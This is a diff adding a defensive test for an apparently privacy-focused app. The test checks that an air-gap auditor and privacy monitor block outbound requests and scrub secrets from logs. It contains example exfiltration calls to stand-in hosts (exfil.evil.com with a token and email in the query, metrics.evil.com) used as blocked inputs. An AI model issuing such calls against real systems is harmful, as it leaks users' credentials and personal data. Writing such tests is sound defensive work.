@@ -14,6 +14,8 @@
 
 import { test, describe } from 'node:test';
 import assert from 'node:assert/strict';
+import fs from 'node:fs';
+import path from 'node:path';
 import React from 'react';
 import { render, screen, cleanup, fireEvent, act } from '@testing-library/react';
 
@@ -29,6 +31,11 @@ import {
   verifyAirGapAttestation,
   type AirGapAttestation,
 } from '../../src/crypto/attestation.ts';
+import {
+  PrivacyMonitor,
+  generateZeroLeakAttestation,
+  verifyZeroLeakAttestation,
+} from '../../src/crypto/privacy_monitor.ts';
 import { PrivacyModal } from '../../src/components/privacy/PrivacyModal.tsx';
 
 describe('Phase 14: Release Hardening & Air-Gap Privacy Attestation (E2E)', () => {
@@ -205,5 +212,63 @@ describe('Phase 14: Release Hardening & Air-Gap Privacy Attestation (E2E)', () =
     });
 
     assert.ok(await screen.findByText(/Attestation Verified: Authentic 0-Byte Air-Gap/i));
+  });
+
+  // -------------------------------------------------------------------------
+  // 5. Release Hardening: S3 Excision, Asset Whitelist & Live Monitor Wiring
+  // -------------------------------------------------------------------------
+  test('Release Hardening: No S3 module exists and AirGapAuditor/PrivacyMonitor allow local WASM while sanitizing blocks', async () => {
+    assert.deepStrictEqual(
+      fs.readdirSync(path.resolve(process.cwd(), 'src/sync')),
+      ['filesystem.ts'],
+      'Only local filesystem sync module may exist in src/sync'
+    );
+
+    const savedFetch = globalThis.fetch;
+    globalThis.fetch = async (input: RequestInfo | URL) =>
+      new Response(new Uint8Array([0, 97, 115, 109]), {
+        status: 200,
+        statusText: typeof input === 'string' ? input : input.toString(),
+      });
+
+    const auditor = new AirGapAuditor();
+    auditor.start();
+    auditor.start(); // Idempotent
+
+    try {
+      const localRes = await fetch('/sieve_core_bg.wasm');
+      assert.strictEqual(localRes.status, 200, 'Self-hosted WASM asset fetch must succeed');
+
+      await assert.rejects(
+        async () => {
+          await fetch('https://exfil.evil.com/leak?token=secret_1234567890&email=user@test.com');
+        },
+        /Air-Gap Zero-Telemetry policy blocked/i
+      );
+
+      assert.strictEqual(auditor.getBlockedCount(), 1);
+      const blockedDispatch = auditor.getDispatches().find((d) => d.blocked);
+      assert.ok(blockedDispatch);
+      assert.strictEqual(blockedDispatch.url.includes('secret_1234567890'), false);
+      assert.strictEqual(blockedDispatch.url.includes('user@test.com'), false);
+      assert.strictEqual(blockedDispatch.url.includes('?'), false);
+    } finally {
+      auditor.stop();
+      globalThis.fetch = savedFetch;
+    }
+
+    const monitor = PrivacyMonitor.getInstance();
+    monitor.clearDispatches();
+    monitor.start();
+    try {
+      await assert.rejects(() => fetch('https://metrics.evil.com/ping'), /Zero-Telemetry policy blocked/i);
+      const zla = await generateZeroLeakAttestation({ sessionId: 'release_hardening_zla' });
+      assert.strictEqual(zla.egress.blockedAttempts, 1);
+      const verified = await verifyZeroLeakAttestation(zla);
+      assert.strictEqual(verified.isValid, true);
+    } finally {
+      monitor.clearDispatches();
+      monitor.stop();
+    }
   });
 });
